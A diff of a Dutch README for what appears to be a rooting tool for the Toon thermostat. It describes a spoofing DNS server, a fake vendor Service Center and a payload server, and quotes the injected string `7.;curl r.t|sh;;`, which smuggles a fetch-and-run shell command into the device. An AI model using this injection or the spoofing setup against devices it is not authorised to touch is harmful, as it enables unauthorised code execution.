@@ -103,7 +103,7 @@ Kies bovenaan één van de twee opties:
 
 ## Wat zit erin en hoe werkt het onder de motorkap?
 
-Alle benodigde root-scripts in deze repo zijn herschreven in POSIX `sh` voor BusyBox op de Toon (op basis van de community-documentatie):
+Onderdelen in deze repository (Python op Windows en POSIX `sh` voor BusyBox op de Toon):
 
 - [toon_root/dns_server.py](toon_root/dns_server.py) — kleine pure-Python UDP DNS-server (`feed.hae.int` & `r.t` / `r.t.*` → laptop-IP, AWS IoT → `0.0.0.0`, rest asynchroon doorgestuurd met lusbeveiliging).
 - [toon_root/protocol.py](toon_root/protocol.py) & [toon_root/http_servers.py](toon_root/http_servers.py) — fake Service Center (`31080`, JWT/Boxtalk/`GetUpgrade`/`RegisterQuby`) + Payload/Asset-webserver (standaard op poort `80` voor de 16-teken `7.;curl r.t|sh;;`-opdracht, met fallback naar `31080`). Zorgt ook voor Unix LF-regeleindes en caching in `%USERPROFILE%\.toon_root_cache`.
